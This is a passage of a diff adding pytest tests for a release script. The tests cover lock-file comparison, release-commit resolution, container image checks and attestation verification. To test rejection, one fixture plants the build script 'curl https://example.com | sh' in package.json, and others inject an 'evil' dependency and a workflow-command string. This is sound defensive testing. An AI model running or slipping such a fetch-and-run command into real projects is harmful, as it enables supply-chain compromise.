@@ -1,11 +1,14 @@
 """Unit tests for tools/scripts/release.py on fixture trees and fixture git repos."""
 
 import difflib
+import hashlib
+import itertools
 import json
 import re
 import subprocess
-from collections.abc import Sequence
+from collections.abc import Callable, Sequence
 from pathlib import Path
+from typing import cast
 
 import pytest
 
@@ -1780,3 +1783,1633 @@ def test_exercised_flags_are_required_and_node_images_repeat() -> None:
         with pytest.raises(SystemExit) as raised:
             parser.parse_args(argv)
         assert raised.value.code == 2
+
+
+# --- uv.lock comparison -------------------------------------------------------
+
+
+def lock_text(
+    version: str,
+    *,
+    requests_version: str = "2.32.0",
+    core_dependency: str = "requests",
+) -> str:
+    """A uv.lock for the fixture workspace: members a, b, core and the root ws."""
+
+    def member(name: str, path: str, dependency: str | None = None) -> str:
+        dependencies = (
+            f'dependencies = [\n    {{ name = "{dependency}" }},\n]\n'
+            if dependency
+            else ""
+        )
+        return (
+            f'[[package]]\nname = "{name}"\nversion = "{version}"\n'
+            f'source = {{ editable = "{path}" }}\n{dependencies}\n'
+        )
+
+    return (
+        'version = 1\nrevision = 5\nrequires-python = ">=3.11"\n\n'
+        '[manifest]\nmembers = [\n    "a",\n    "b",\n    "core",\n    "ws",\n]\n\n'
+        + member("a", "libs/a")
+        + member("b", "libs/b")
+        + member("core", "apps/core", core_dependency)
+        + f'[[package]]\nname = "requests"\nversion = "{requests_version}"\n'
+        'source = { registry = "https://pypi.org/simple" }\n\n'
+        f'[[package]]\nname = "ws"\nversion = "{version}"\n'
+        'source = { virtual = "." }\n'
+    )
+
+
+def lock_delta(before: str, after: str, version: str = "0.0.1") -> bool:
+    return release.lock_delta_is_workspace_versions_only(
+        before.encode(), after.encode(), version
+    )
+
+
+def test_lock_delta_accepts_only_workspace_version_changes() -> None:
+    assert lock_delta(lock_text(ZERO), lock_text("0.0.1"))
+    assert lock_delta(lock_text("0.0.1"), lock_text("0.0.1"))
+
+
+@pytest.mark.parametrize(
+    "after",
+    [
+        lock_text("0.0.1", requests_version="9.9.9"),
+        lock_text("0.0.1", core_dependency="evil"),
+        lock_text("0.0.2"),
+        lock_text("0.0.1") + "\n[extra]\nkey = 1\n",
+        lock_text("0.0.1").replace("requires-python", "requires-pythons"),
+        lock_text("0.0.1").replace('"core",\n    "ws"', '"ws"'),
+        lock_text("0.0.1").replace("revision = 5", "revision = 6"),
+    ],
+    ids=[
+        "third-party version",
+        "workspace dependency",
+        "workspace version is not X",
+        "extra table",
+        "header key",
+        "manifest members",
+        "revision",
+    ],
+)
+def test_lock_delta_rejects_everything_else(after: str) -> None:
+    assert not lock_delta(lock_text(ZERO), after)
+
+
+REGISTRY_SOURCE = 'source = { registry = "https://pypi.org/simple" }'
+
+
+def relabel_requests(text: str, version: str, source: str) -> str:
+    """The third-party ``requests`` entry with another version and source."""
+    return text.replace(
+        f'name = "requests"\nversion = "2.32.0"\n{REGISTRY_SOURCE}',
+        f'name = "requests"\nversion = "{version}"\n{source}',
+    )
+
+
+def test_lock_delta_masks_a_version_only_when_both_sides_are_workspace_members() -> (
+    None
+):
+    before = lock_text(ZERO)
+    workspace = 'source = { editable = "libs/evil" }'
+    # A registry package relabelled as a workspace member, with a masked version.
+    assert not lock_delta(
+        before, relabel_requests(lock_text("0.0.1"), "0.0.1", workspace)
+    )
+    # The same relabelling on both sides hides nothing but the source must still match.
+    both = relabel_requests(before, "0.0.0", workspace)
+    assert lock_delta(both, relabel_requests(lock_text("0.0.1"), "0.0.1", workspace))
+    moved = 'source = { editable = "libs/other" }'
+    assert not lock_delta(both, relabel_requests(lock_text("0.0.1"), "0.0.1", moved))
+    # A registry package that merely has the release version is not masked.
+    assert not lock_delta(
+        before, relabel_requests(lock_text("0.0.1"), "0.0.1", REGISTRY_SOURCE)
+    )
+
+
+def test_lock_delta_rejects_reordered_and_missing_packages() -> None:
+    before = lock_text(ZERO)
+    after = lock_text("0.0.1")
+    first, rest = after.split("[[package]]\n", 1)
+    packages = ["[[package]]\n" + part for part in rest.split("[[package]]\n")]
+    reordered = first + "".join(reversed(packages))
+    assert not lock_delta(before, reordered)
+    assert not lock_delta(before, first + "".join(packages[1:]))
+    assert not lock_delta(before, after + '[[package]]\nname = "new"\nversion = "1"\n')
+
+
+@pytest.mark.parametrize("text", ["not = [toml", "", "version = 1\n"])
+def test_lock_delta_rejects_unreadable_locks(text: str) -> None:
+    assert not lock_delta(lock_text(ZERO), text)
+    assert not lock_delta(text, lock_text("0.0.1"))
+
+
+# --- resolve -------------------------------------------------------------------
+
+Edit = Callable[[dict[str, bytes]], None]
+
+
+def release_commit(
+    root: Path,
+    version: str = "0.0.1",
+    subject: str | None = None,
+    *,
+    lock: str | None = None,
+    edit: Edit | None = None,
+    files: dict[str, str] | None = None,
+) -> str:
+    """Commit what `bump` would produce, optionally altered by ``edit`` or extra files."""
+    rendered = release.render_bump(WorkingTree(root), version)
+    if edit is not None:
+        edit(rendered)
+    for path, data in rendered.items():
+        (root / path).write_bytes(data)
+    write(root, "uv.lock", lock if lock is not None else lock_text(version))
+    for path, text in (files or {}).items():
+        write(root, path, text)
+    git(root, "add", ".")
+    return commit(root, subject or f"chore(release): {version} (#5)")
+
+
+@pytest.fixture
+def lock_repo(repo: Path) -> Path:
+    write(repo, "uv.lock", lock_text(ZERO))
+    git(repo, "add", ".")
+    commit(repo, "chore: adds the lock")
+    return repo
+
+
+def resolve(
+    root: Path,
+    capsys: pytest.CaptureFixture[str],
+    version: str = "0.0.1",
+    *args: str,
+) -> tuple[int, str, str]:
+    git(root, "update-ref", "refs/remotes/origin/main", "HEAD")
+    capsys.readouterr()
+    code = release.main(["resolve", version, *args], root=root)
+    captured = capsys.readouterr()
+    return code, captured.out, captured.err
+
+
+def test_resolve_returns_the_release_commit_not_head(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    released = release_commit(lock_repo)
+    commit(lock_repo, "feat: unrelated")
+    assert resolve(lock_repo, capsys) == (0, released + "\n", "")
+
+
+@pytest.mark.parametrize("suffix", ["", " (#5)", " (#12345)"])
+def test_resolve_accepts_the_squash_subject_with_or_without_a_pr_number(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str], suffix: str
+) -> None:
+    released = release_commit(lock_repo, subject=f"chore(release): 0.0.1{suffix}")
+    assert resolve(lock_repo, capsys)[:2] == (0, released + "\n")
+
+
+def test_resolve_follows_the_given_ref(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    released = release_commit(lock_repo)
+    commit(lock_repo, "feat: unrelated")
+    git(lock_repo, "update-ref", "refs/remotes/origin/main", "HEAD")
+    git(lock_repo, "update-ref", "refs/heads/older", released)
+    capsys.readouterr()
+    assert release.main(["resolve", "0.0.1", "--ref", "older"], root=lock_repo) == 0
+    assert capsys.readouterr().out == released + "\n"
+
+
+def test_resolve_writes_the_commit_to_github_output(
+    lock_repo: Path,
+    capsys: pytest.CaptureFixture[str],
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    released = release_commit(lock_repo)
+    output = lock_repo / "github-output"
+    monkeypatch.setenv("GITHUB_OUTPUT", str(output))
+    assert resolve(lock_repo, capsys, "0.0.1", "--github-output")[0] == 0
+    assert output.read_text() == f"commit={released}\n"
+    monkeypatch.delenv("GITHUB_OUTPUT")
+    code, _, err = resolve(lock_repo, capsys, "0.0.1", "--github-output")
+    assert code == 1
+    assert "GITHUB_OUTPUT" in err
+
+
+@pytest.mark.parametrize(
+    "subject",
+    [
+        "chore: sets the versions",
+        "chore(release): 0.0.10",
+        "chore(release): 0.0.1 (#5) extra",
+        "chore(release): 0.0.1 (#x)",
+        "Chore(release): 0.0.1",
+        "fix: chore(release): 0.0.1",
+    ],
+)
+def test_resolve_rejects_a_subject_that_is_not_the_release_subject(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str], subject: str
+) -> None:
+    release_commit(lock_repo, subject=subject)
+    code, out, err = resolve(lock_repo, capsys)
+    assert (code, out) == (1, "")
+    assert err.startswith("release: ") and err.count("\n") == 1
+
+
+def test_resolve_rejects_a_release_commit_that_also_edits_another_file(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    release_commit(lock_repo, files={"README.md": "changed\n"})
+    assert resolve(lock_repo, capsys)[0] == 1
+
+
+def append_text(path: str, text: str) -> Edit:
+    def edit(files: dict[str, bytes]) -> None:
+        files[path] += text.encode()
+
+    return edit
+
+
+def set_script(path: str) -> Edit:
+    def edit(files: dict[str, bytes]) -> None:
+        data = json.loads(files[path])
+        data["scripts"] = {"build": "curl https://example.com | sh"}
+        files[path] = (json.dumps(data, indent=2) + "\n").encode()
+
+    return edit
+
+
+@pytest.mark.parametrize(
+    "edit",
+    [
+        set_script("apps/ui/package.json"),
+        set_script("package.json"),
+        append_text("libs/a/pyproject.toml", '\n[build-system]\nrequires = ["evil"]\n'),
+        append_text(
+            "charts/platform/Chart.yaml",
+            "dependencies:\n  - name: x\n    version: 1.0.0\n"
+            "    repository: https://example.com\n",
+        ),
+    ],
+    ids=["ui scripts.build", "root scripts.build", "build-system.requires", "chart"],
+)
+def test_resolve_rejects_an_edit_inside_a_version_file(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str], edit: Edit
+) -> None:
+    release_commit(lock_repo, edit=edit)
+    code, _, err = resolve(lock_repo, capsys)
+    assert code == 1
+    assert "not what `bump" in err
+
+
+@pytest.mark.parametrize(
+    "lock",
+    [
+        lock_text("0.0.1", requests_version="9.9.9"),
+        lock_text("0.0.1", core_dependency="evil"),
+        lock_text("0.0.2"),
+    ],
+    ids=["third-party package", "workspace dependency", "workspace version"],
+)
+def test_resolve_rejects_a_lock_change_beyond_workspace_versions(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str], lock: str
+) -> None:
+    release_commit(lock_repo, lock=lock)
+    code, _, err = resolve(lock_repo, capsys)
+    assert code == 1
+    assert "uv.lock" in err
+
+
+def test_resolve_rejects_two_release_commits_for_the_same_version(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    release_commit(lock_repo)
+    release_commit(lock_repo, "0.0.2", "chore: moves on")
+    release_commit(lock_repo, "0.0.1", "chore(release): 0.0.1 (#9)")
+    code, _, err = resolve(lock_repo, capsys)
+    assert code == 1
+    assert "2 commits" in err
+
+
+def test_resolve_ignores_a_later_commit_that_adds_a_package_at_the_version(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    released = release_commit(lock_repo)
+    write(
+        lock_repo, "libs/c/pyproject.toml", '[project]\nname = "c"\nversion = "0.0.1"\n'
+    )
+    git(lock_repo, "add", ".")
+    commit(lock_repo, "feat: adds a package")
+    assert resolve(lock_repo, capsys)[:2] == (0, released + "\n")
+
+
+def test_resolve_does_not_count_a_package_absent_from_the_parent_as_a_change(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    released = release_commit(lock_repo)
+    write(
+        lock_repo, "libs/c/pyproject.toml", '[project]\nname = "c"\nversion = "0.0.1"\n'
+    )
+    git(lock_repo, "add", ".")
+    commit(lock_repo, "chore(release): 0.0.1 (#6)")
+    assert resolve(lock_repo, capsys)[:2] == (0, released + "\n")
+
+
+def test_resolve_needs_the_parent_to_hold_another_version(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    released = release_commit(lock_repo)
+    path = lock_repo / "libs/a/pyproject.toml"
+    path.write_text(path.read_text() + 'description = "x"\n')
+    git(lock_repo, "add", ".")
+    commit(lock_repo, "chore(release): 0.0.1 (#7)")
+    assert resolve(lock_repo, capsys)[:2] == (0, released + "\n")
+
+
+def test_resolve_rejects_a_release_commit_that_adds_a_version_file(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    release_commit(
+        lock_repo,
+        files={"libs/c/pyproject.toml": '[project]\nname = "c"\nversion = "0.0.1"\n'},
+    )
+    code, _, err = resolve(lock_repo, capsys)
+    assert code == 1
+    assert "version files" in err
+
+
+def test_resolve_rejects_a_release_commit_that_moves_a_version_file(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    source = lock_repo / "libs/b/pyproject.toml"
+    renamed = lock_repo / "libs/c/pyproject.toml"
+    renamed.parent.mkdir()
+    source.rename(renamed)
+    git(lock_repo, "add", ".")
+    commit(lock_repo, "chore: renames b to c")
+    # The rename would show only the new path without --no-renames.
+    for path, data in release.render_bump(WorkingTree(lock_repo), "0.0.1").items():
+        (lock_repo / path).write_bytes(data)
+    write(lock_repo, "uv.lock", lock_text("0.0.1"))
+    renamed.rename(lock_repo / "libs/b/pyproject.toml")
+    git(lock_repo, "add", ".")
+    commit(lock_repo, "chore(release): 0.0.1 (#5)")
+    assert resolve(lock_repo, capsys)[0] == 1
+
+
+def test_resolve_does_not_follow_a_release_made_on_a_second_parent(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    git(lock_repo, "checkout", "-b", "side")
+    release_commit(lock_repo)
+    git(lock_repo, "checkout", "main")
+    commit(lock_repo, "fix: on main")
+    git(lock_repo, "merge", "--no-ff", "side", "-m", "Merge side")
+    code, _, err = resolve(lock_repo, capsys)
+    assert code == 1
+    assert "no commit" in err
+
+
+def test_resolve_fails_without_a_release_commit(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    commit(lock_repo, "fix: nothing to release")
+    code, out, err = resolve(lock_repo, capsys)
+    assert (code, out) == (1, "")
+    assert "no commit" in err
+
+
+def test_resolve_fails_in_a_shallow_clone(
+    lock_repo: Path, tmp_path_factory: pytest.TempPathFactory
+) -> None:
+    release_commit(lock_repo)
+    commit(lock_repo, "feat: unrelated")
+    clone = tmp_path_factory.mktemp("clone")
+    # Deep enough to hold the release commit and its parent: only the shallow check
+    # stops this clone.
+    git(clone, "clone", "--depth", "3", f"file://{lock_repo}", "shallow")
+    shallow = clone / "shallow"
+    assert git(shallow, "rev-parse", "--is-shallow-repository") == "true"
+    git(shallow, "update-ref", "refs/remotes/origin/main", "HEAD")
+    assert release.main(["resolve", "0.0.1"], root=shallow) == 1
+
+
+def test_resolve_ignores_a_release_subject_commit_that_sets_another_version(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    release_commit(lock_repo, "0.0.2", "chore(release): 0.0.1 (#9)")
+    released = release_commit(lock_repo)
+    assert resolve(lock_repo, capsys)[:2] == (0, released + "\n")
+
+
+def test_resolve_does_not_count_a_missing_version_key_as_a_change(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    released = release_commit(lock_repo)
+    # The parent of the next release-subject commit holds the release version
+    # everywhere except where the root package.json has no version key.
+    path = lock_repo / "package.json"
+    data = json.loads(path.read_text())
+    del data["version"]
+    path.write_text(json.dumps(data, indent=2) + "\n")
+    git(lock_repo, "add", ".")
+    commit(lock_repo, "fix: drops the root version")
+    release_commit(lock_repo, "0.0.1", "chore(release): 0.0.1 (#9)")
+    assert resolve(lock_repo, capsys)[:2] == (0, released + "\n")
+
+
+def test_version_bump_check_rejects_an_empty_change_set(repo: Path) -> None:
+    before = GitCommit(repo, "HEAD")
+    with pytest.raises(release.ReleaseError, match="nothing changed"):
+        release.require_version_bump_only(before, before, [], ZERO)
+
+
+def test_resolve_works_in_a_full_clone_against_origin_main(
+    lock_repo: Path, tmp_path_factory: pytest.TempPathFactory
+) -> None:
+    released = release_commit(lock_repo)
+    clone = tmp_path_factory.mktemp("clone") / "full"
+    git(clone.parent, "clone", f"file://{lock_repo}", "full")
+    code = release.main(["resolve", "0.0.1"], root=clone)
+    assert (code, git(clone, "rev-parse", "origin/main")) == (0, released)
+
+
+@pytest.mark.parametrize("version", ["1.0", "v0.0.1", "0.0.1\n", "01.0.0"])
+def test_resolve_rejects_a_malformed_version_as_a_usage_error(version: str) -> None:
+    with pytest.raises(SystemExit) as raised:
+        release.main(["resolve", version], root=ROOT)
+    assert raised.value.code == 2
+
+
+def test_resolve_rejects_an_option_like_ref(
+    lock_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    assert resolve(lock_repo, capsys, "0.0.1", "--ref=--all")[0] == 1
+
+
+# --- images plan -----------------------------------------------------------------
+
+REGISTRY_PREFIX = "ghcr.io/agent-director"
+SUBSTRATE_DOCKERFILE = "ARG AGENT_SUBSTRATE_VERSION=v1.0.1\n" + "".join(
+    f"FROM scratch AS {name}\nARG AGENT_SUBSTRATE_VERSION\n"
+    'LABEL io.agent-director.upstream-version="${AGENT_SUBSTRATE_VERSION}"\n'
+    for name in ("ateapi", "atecontroller")
+)
+PLAN_NAMES = ["ateapi", "atecontroller", "relay", "unified-api"]
+REVISION = "org.opencontainers.image.revision"
+STATUS = "io.agent-director.status"
+UPSTREAM = "io.agent-director.upstream-version"
+
+
+def image_digest(name: str) -> str:
+    return "sha256:" + hashlib.sha256(name.encode()).hexdigest()
+
+
+@pytest.fixture
+def plan_repo(repo: Path) -> Path:
+    write(repo, "images/agent-substrate/Dockerfile", SUBSTRATE_DOCKERFILE)
+    write(repo, "images/relay/Dockerfile", DOCKERFILE)
+    write(repo, "images/unified-api/Dockerfile", DOCKERFILE)
+    git(repo, "add", ".")
+    commit(repo, "feat: adds images")
+    return repo
+
+
+class FakeRegistry:
+    """A fake crane over tags (reference to digest) and labels (digest to labels)."""
+
+    def __init__(self) -> None:
+        self.tags: dict[str, str] = {}
+        self.labels: dict[str, object] = {}
+        self.failures: dict[str, tuple[int, str]] = {}
+        self.calls: list[list[str]] = []
+
+    def __call__(self, argv: Sequence[str]) -> subprocess.CompletedProcess[str]:
+        self.calls.append(list(argv))
+        command, reference = argv[1], argv[-1]
+        if reference in self.failures:
+            code, stderr = self.failures[reference]
+            return subprocess.CompletedProcess(list(argv), code, "", stderr)
+        if command == "digest" and reference in self.tags:
+            return subprocess.CompletedProcess(
+                list(argv), 0, self.tags[reference] + "\n", ""
+            )
+        if command == "digest":
+            stderr = f"Error: GET {reference}: MANIFEST_UNKNOWN: manifest unknown"
+            return subprocess.CompletedProcess(list(argv), 1, "", stderr)
+        if command == "config":
+            labels = self.labels.get(reference.split("@")[1])
+            output = json.dumps({"config": {"Labels": labels}})
+            return subprocess.CompletedProcess(list(argv), 0, output, "")
+        assert command == "tag"
+        repository, digest = argv[2].split("@")
+        self.tags[f"{repository}:{argv[3]}"] = digest
+        return subprocess.CompletedProcess(list(argv), 0, "", "")
+
+    def tagging(self) -> list[list[str]]:
+        return [call for call in self.calls if call[1] == "tag"]
+
+
+def plan_registry(sha: str, tag: str | None = None) -> FakeRegistry:
+    registry = FakeRegistry()
+    for name in PLAN_NAMES:
+        digest = image_digest(name)
+        registry.tags[f"{REGISTRY_PREFIX}/{name}:{tag or sha}"] = digest
+        labels = {REVISION: sha}
+        if name.startswith("ate"):
+            labels[UPSTREAM] = "v1.0.1"
+        if name == "relay":
+            labels[STATUS] = "placeholder"
+        registry.labels[digest] = labels
+    return registry
+
+
+def run_images(
+    root: Path,
+    capsys: pytest.CaptureFixture[str],
+    sha: str,
+    registry: FakeRegistry,
+) -> tuple[int, str, str]:
+    capsys.readouterr()
+    code = release.main(["images", sha], root=root, runner=registry)
+    captured = capsys.readouterr()
+    return code, captured.out, captured.err
+
+
+def test_images_plan_reads_digest_labels_and_flags(
+    plan_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    sha = head(plan_repo)
+    registry = plan_registry(sha)
+    code, out, err = run_images(plan_repo, capsys, sha, registry)
+    assert (code, err) == (0, "")
+    assert out.count("\n") == 1
+    assert json.loads(out) == [
+        {
+            "name": name,
+            "digest": image_digest(name),
+            "placeholder": name == "relay",
+            "upstream": "1.0.1" if name.startswith("ate") else None,
+        }
+        for name in PLAN_NAMES
+    ]
+    assert [call[:2] for call in registry.calls[:2]] == [
+        ["crane", "digest"],
+        ["crane", "config"],
+    ]
+    assert registry.calls[0][2] == f"{REGISTRY_PREFIX}/ateapi:{sha}"
+    assert registry.calls[1][2:] == [
+        "--platform",
+        "linux/amd64",
+        f"{REGISTRY_PREFIX}/ateapi@{image_digest('ateapi')}",
+    ]
+
+
+def test_images_plan_follows_the_discovered_images_not_a_list(
+    plan_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    write(plan_repo, "images/extra/Dockerfile", DOCKERFILE)
+    git(plan_repo, "add", ".")
+    sha = commit(plan_repo, "feat: adds extra")
+    registry = plan_registry(sha)
+    registry.tags[f"{REGISTRY_PREFIX}/extra:{sha}"] = image_digest("extra")
+    registry.labels[image_digest("extra")] = {REVISION: sha}
+    code, out, _ = run_images(plan_repo, capsys, sha, registry)
+    assert code == 0
+    assert [image["name"] for image in json.loads(out)] == [
+        "ateapi",
+        "atecontroller",
+        "extra",
+        "relay",
+        "unified-api",
+    ]
+
+
+def test_images_plan_can_look_up_another_tag_and_still_binds_the_revision(
+    plan_repo: Path,
+) -> None:
+    sha = head(plan_repo)
+    registry = plan_registry(sha, tag="0.0.1")
+    found = release.image_plan(plan_repo, sha, registry, tag="0.0.1")
+    assert [image.name for image in found] == PLAN_NAMES
+    assert registry.calls[0][2] == f"{REGISTRY_PREFIX}/ateapi:0.0.1"
+    registry.labels[image_digest("relay")] = {REVISION: "f" * 40, STATUS: "placeholder"}
+    with pytest.raises(release.ReleaseError, match="relay"):
+        release.image_plan(plan_repo, sha, registry, tag="0.0.1")
+
+
+def break_registry(registry: FakeRegistry, sha: str, how: str) -> None:
+    digest = image_digest("relay")
+    if how == "revision":
+        registry.labels[digest] = {REVISION: "f" * 40, STATUS: "placeholder"}
+    elif how == "no revision":
+        registry.labels[digest] = {STATUS: "placeholder"}
+    elif how == "no labels":
+        registry.labels[digest] = None
+    elif how == "labels not an object":
+        registry.labels[digest] = ["x"]
+    elif how == "digest":
+        registry.tags[f"{REGISTRY_PREFIX}/relay:{sha}"] = "sha256:abc"
+    elif how == "digest with a second line":
+        registry.tags[f"{REGISTRY_PREFIX}/relay:{sha}"] = image_digest("relay") + "\nx"
+    elif how == "digest in capitals":
+        registry.tags[f"{REGISTRY_PREFIX}/relay:{sha}"] = image_digest("relay").upper()
+    elif how == "status":
+        registry.labels[digest] = {REVISION: sha, STATUS: "deprecated"}
+    elif how == "upstream mismatch":
+        registry.labels[image_digest("ateapi")] = {REVISION: sha, UPSTREAM: "v1.0.2"}
+    elif how == "upstream missing":
+        registry.labels[image_digest("atecontroller")] = {REVISION: sha}
+    elif how == "upstream empty":
+        registry.labels[image_digest("atecontroller")] = {REVISION: sha, UPSTREAM: ""}
+    elif how == "digest lookup":
+        registry.failures[f"{REGISTRY_PREFIX}/relay:{sha}"] = (1, "denied\n::error::x")
+    elif how == "absent":
+        del registry.tags[f"{REGISTRY_PREFIX}/relay:{sha}"]
+    elif how == "config lookup":
+        registry.failures[f"{REGISTRY_PREFIX}/relay@{digest}"] = (1, "denied")
+    else:
+        raise AssertionError(how)
+
+
+@pytest.mark.parametrize(
+    "how",
+    [
+        "revision",
+        "no revision",
+        "no labels",
+        "labels not an object",
+        "digest",
+        "digest with a second line",
+        "digest in capitals",
+        "status",
+        "upstream mismatch",
+        "upstream missing",
+        "upstream empty",
+        "digest lookup",
+        "absent",
+        "config lookup",
+    ],
+)
+def test_images_plan_rejects_each_bad_image(
+    plan_repo: Path, capsys: pytest.CaptureFixture[str], how: str
+) -> None:
+    sha = head(plan_repo)
+    registry = plan_registry(sha)
+    break_registry(registry, sha, how)
+    code, out, err = run_images(plan_repo, capsys, sha, registry)
+    assert (code, out) == (1, "")
+    assert err.startswith("release: ") and err.count("\n") == 1
+    assert ("ate" if how.startswith("upstream") else "relay") in err
+    if how == "absent":
+        assert "registry has no" in err
+
+
+def test_images_plan_rejects_a_sha_that_is_not_in_the_repository(
+    plan_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    registry = plan_registry("f" * 40)
+    code, out, err = run_images(plan_repo, capsys, "f" * 40, registry)
+    assert (code, out) == (1, "")
+    assert err.startswith("release: ") and registry.calls == []
+
+
+def test_images_plan_rejects_a_substrate_dockerfile_without_one_version_argument(
+    plan_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    for text in (
+        SUBSTRATE_DOCKERFILE.replace("ARG AGENT_SUBSTRATE_VERSION=v1.0.1\n", "", 1),
+        "ARG AGENT_SUBSTRATE_VERSION=v1.0.0\n" + SUBSTRATE_DOCKERFILE,
+    ):
+        write(plan_repo, "images/agent-substrate/Dockerfile", text)
+        git(plan_repo, "add", ".")
+        sha = commit(plan_repo, "fix: changes the argument")
+        code, _, err = run_images(plan_repo, capsys, sha, plan_registry(sha))
+        assert code == 1
+        assert "AGENT_SUBSTRATE_VERSION" in err
+
+
+def test_images_plan_escapes_untrusted_registry_text(
+    plan_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    sha = head(plan_repo)
+    registry = plan_registry(sha)
+    break_registry(registry, sha, "digest lookup")
+    code, _, err = run_images(plan_repo, capsys, sha, registry)
+    # The failure text has a newline and a workflow command; neither may start a line.
+    assert code == 1
+    assert err.count("\n") == 1
+    assert "\\n::error::x" in err
+
+
+def test_images_plan_keeps_only_one_leading_v_off_the_upstream(
+    plan_repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    write(
+        plan_repo,
+        "images/agent-substrate/Dockerfile",
+        SUBSTRATE_DOCKERFILE.replace("=v1.0.1", "=vv1.0.1"),
+    )
+    git(plan_repo, "add", ".")
+    sha = commit(plan_repo, "fix: odd version")
+    registry = plan_registry(sha)
+    for name in ("ateapi", "atecontroller"):
+        registry.labels[image_digest(name)] = {REVISION: sha, UPSTREAM: "vv1.0.1"}
+    code, out, _ = run_images(plan_repo, capsys, sha, registry)
+    assert code == 0
+    assert json.loads(out)[0]["upstream"] == "v1.0.1"
+
+
+# --- verify-attestations ---------------------------------------------------------
+
+SIGNER = "agent-director/platform/.github/workflows/_build-scan-push.yml"
+
+
+def image_entry(name: str, upstream: str | None = None) -> dict[str, object]:
+    return {
+        "name": name,
+        "digest": image_digest(name),
+        "placeholder": False,
+        "upstream": upstream,
+    }
+
+
+def write_images(root: Path, images: Sequence[dict[str, object]]) -> Path:
+    return write_json(root, "images.json", list(images))
+
+
+def attestation(
+    name: str,
+    source: str,
+    *,
+    trigger: str = "push",
+    workflow_sha: str | None = None,
+    subject: str | None = None,
+    subject_digest: str | None = None,
+) -> dict[str, object]:
+    """One `gh attestation verify --format json` result (the measured shape)."""
+    return {
+        "attestation": {"bundle": {}},
+        "verificationResult": {
+            "signature": {
+                "certificate": {
+                    "sourceRepositoryDigest": source,
+                    "sourceRepositoryRef": "refs/heads/main",
+                    "githubWorkflowTrigger": trigger,
+                    "githubWorkflowSHA": workflow_sha or source,
+                }
+            },
+            "statement": {
+                "subject": [
+                    {
+                        "name": f"{REGISTRY_PREFIX}/{subject or name}",
+                        "digest": {
+                            "sha256": (
+                                subject_digest or image_digest(name)
+                            ).removeprefix("sha256:")
+                        },
+                    }
+                ]
+            },
+        },
+    }
+
+
+class FakeGh:
+    def __init__(self, results: dict[str, list[object] | str]) -> None:
+        self.results = results
+        self.failing: set[str] = set()
+        self.calls: list[list[str]] = []
+
+    def __call__(self, argv: Sequence[str]) -> subprocess.CompletedProcess[str]:
+        self.calls.append(list(argv))
+        if list(argv) == ["gh", "--version"]:
+            return subprocess.CompletedProcess(
+                list(argv), 0, "gh version 2.107.0 (2026-01-01)\nhttps://x\n", ""
+            )
+        name = argv[3].rsplit("/", 1)[1].split("@")[0]
+        if name in self.failing:
+            return subprocess.CompletedProcess(list(argv), 1, "", "no match\n::x::")
+        found = self.results[name]
+        output = found if isinstance(found, str) else json.dumps(found)
+        return subprocess.CompletedProcess(list(argv), 0, output, "")
+
+
+@pytest.fixture
+def chain(repo: Path) -> list[str]:
+    """Four first-parent commits on origin/main, oldest first, then one off-chain commit."""
+    shas = [head(repo)] + [commit(repo, f"fix: change {n}") for n in range(3)]
+    git(repo, "update-ref", "refs/remotes/origin/main", "HEAD")
+    git(repo, "checkout", "-q", "-b", "side", shas[0])
+    shas.append(commit(repo, "feat: only on the side"))
+    git(repo, "checkout", "-q", "main")
+    return shas
+
+
+def run_verify(
+    root: Path,
+    capsys: pytest.CaptureFixture[str],
+    sha: str,
+    images: Sequence[dict[str, object]],
+    gh: FakeGh,
+) -> tuple[int, str]:
+    path = write_images(root, images)
+    capsys.readouterr()
+    code = release.main(
+        ["verify-attestations", sha, "--images", str(path)], root=root, runner=gh
+    )
+    return code, capsys.readouterr().err
+
+
+def verified(
+    root: Path,
+    capsys: pytest.CaptureFixture[str],
+    sha: str,
+    results: Sequence[object],
+) -> tuple[int, str]:
+    gh = FakeGh({"relay": list(results)})
+    return run_verify(root, capsys, sha, [image_entry("relay")], gh)
+
+
+def test_verify_attestations_passes_when_the_attested_commit_is_the_release_commit(
+    repo: Path, chain: list[str], capsys: pytest.CaptureFixture[str]
+) -> None:
+    gh = FakeGh(
+        {
+            "relay": [attestation("relay", chain[2])],
+            "ateapi": [attestation("ateapi", chain[2])],
+        }
+    )
+    images = [image_entry("relay"), image_entry("ateapi", "1.0.1")]
+    assert run_verify(repo, capsys, chain[2], images, gh) == (0, "")
+    assert len(gh.calls) == 2
+
+
+def test_verify_attestations_passes_for_a_later_batch_commit(
+    repo: Path, chain: list[str], capsys: pytest.CaptureFixture[str]
+) -> None:
+    assert verified(repo, capsys, chain[1], [attestation("relay", chain[3])]) == (0, "")
+
+
+def test_verify_attestations_command_line_pins_the_signer_and_the_source(
+    repo: Path, chain: list[str], capsys: pytest.CaptureFixture[str]
+) -> None:
+    gh = FakeGh({"relay": [attestation("relay", chain[1])]})
+    run_verify(repo, capsys, chain[1], [image_entry("relay")], gh)
+    assert gh.calls == [
+        [
+            "gh",
+            "attestation",
+            "verify",
